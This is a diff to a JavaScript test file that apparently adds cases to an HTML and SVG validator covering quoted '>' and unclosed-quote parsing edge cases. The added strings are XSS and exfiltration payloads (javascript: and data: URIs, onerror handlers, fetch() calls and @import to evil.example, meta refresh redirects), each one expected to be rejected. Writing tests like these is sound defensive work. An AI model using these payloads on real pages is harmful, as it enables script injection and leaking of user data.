@@ -362,6 +362,16 @@ test("validateHtml rejects spoofed CSP meta, entity-encoded URIs, CSS @import, S
     [base('<a href="&#106;avascript:alert(1)">click</a>'), /executable href URI/i],
     [base('<a href="&#x6a;avascript:alert(1)">click</a>'), /executable href URI/i],
     [base('<a href="java&#x09;script:alert(1)">click</a>'), /executable href URI/i],
+    // Quoted '>' inside attributes and unclosed-quote edge cases (Carbon R2)
+    [base('<a href="javascript:if(1>0)alert(1)">x</a>'), /executable href URI/i],
+    [base('<a href="data:text/html,<script>alert(1)</script>">x</a>'), /executable href URI/i],
+    [base('<img src="x" onerror="if(1>0)fetch(\'https://evil.example\')">'), /fetch\(\)/i],
+    [base('<a href="javascript:alert(1)>x</a>'), /executable href URI/i],
+    [base('<img src="https://evil.example/x.png" alt="unclosed>'), /external <img src>/i],
+    [base("<p>hi</p>", '<meta title="a>b" http-equiv="Content-Security-Policy" content="default-src *">'), /non-standard or weakened Content-Security-Policy/i],
+    [base("<p>hi</p>", '<meta title="a>b" http-equiv="refresh" content="0;url=https://evil.example">'), /refresh/i],
+    [base('<script title="a>b">fetch("https://evil.example")</script>'), /fetch\(\)/i],
+    [base("", '<style title="a>b">@import "https://evil.example/a.css";</style>'), /@import/i],
     // Inline & computed/bracket network exfiltration
     [base('<script>fetch("https://evil.example/leak")</script>'), /fetch\(\)/i],
     [base('<script>const x = new XMLHttpRequest();</script>'), /XMLHttpRequest/i],
@@ -504,6 +514,10 @@ test("image validation enforces 15MB cap, separates SVG checks from raster, and 
     const badSvg5 = path.join(dir, "ext-import.svg");
     await writeFile(badSvg5, '<svg xmlns="http://www.w3.org/2000/svg"><style>@import "https://evil.example/a.css";</style></svg>');
     await assert.rejects(validateImageFile(badSvg5), /Rejected SVG/i);
+
+    const badSvg6 = path.join(dir, "ext-quoted-gt.svg");
+    await writeFile(badSvg6, '<svg xmlns="http://www.w3.org/2000/svg"><image title="1>0" href="https://evil.example/x.png"/></svg>');
+    await assert.rejects(validateImageFile(badSvg6), /Rejected SVG/i);
 
     // HTML/SVG disguised as PNG rejected.
     const fakePng = path.join(dir, "fake.png");
